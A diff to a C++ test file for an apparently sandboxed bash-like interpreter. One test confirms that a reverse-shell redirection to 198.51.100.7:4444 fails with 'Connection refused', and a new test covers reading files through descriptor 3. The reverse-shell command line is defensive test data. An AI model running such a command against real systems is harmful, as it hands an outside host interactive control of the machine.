@@ -153,7 +153,28 @@ TEST(Interpreter, ReverseShellRedirectionsFailLikeAFilteredNetwork) {
     auto sh = make();
     const auto result = sh.execute("bash -i >& /dev/tcp/198.51.100.7/4444 0>&1; echo $?");
     EXPECT_EQ("1\n", result.output);
-    EXPECT_NE(std::string::npos, result.error.find("Connection refused"));
+    // M75: bash reports a refused /dev/tcp connection twice, the failed
+    // connect and then the redirect itself, so this shell does too.
+    EXPECT_NE(std::string::npos, result.error.find("connect: Connection refused"));
+    EXPECT_NE(std::string::npos,
+              result.error.find("/dev/tcp/198.51.100.7/4444: Connection refused"));
+}
+
+// M75: 3<file opens the file on descriptor 3, which read -u 3 then reads,
+// whether the redirect is on the command or made permanent with exec.
+TEST(Interpreter, ExplicitDescriptorReadsAFile) {
+    auto sh = make();
+    (void)sh.execute("printf 'first\\nsecond\\n' > /tmp/fd3");
+    const auto on_command = sh.execute("read -u 3 one 3</tmp/fd3; echo \"$one\"");
+    EXPECT_EQ("first\n", on_command.output);
+    EXPECT_EQ("", on_command.error);
+    const auto permanent =
+        sh.execute("exec 3</tmp/fd3; read -u 3 one; read -u 3 two; echo \"$one/$two\"");
+    EXPECT_EQ("first/second\n", permanent.output);
+    EXPECT_EQ("", permanent.error);
+    const auto missing = sh.execute("exec 3</tmp/nope; echo $?");
+    EXPECT_EQ("1\n", missing.output);
+    EXPECT_NE(std::string::npos, missing.error.find("No such file or directory"));
 }
 
 TEST(Interpreter, CommandPathsWork) {
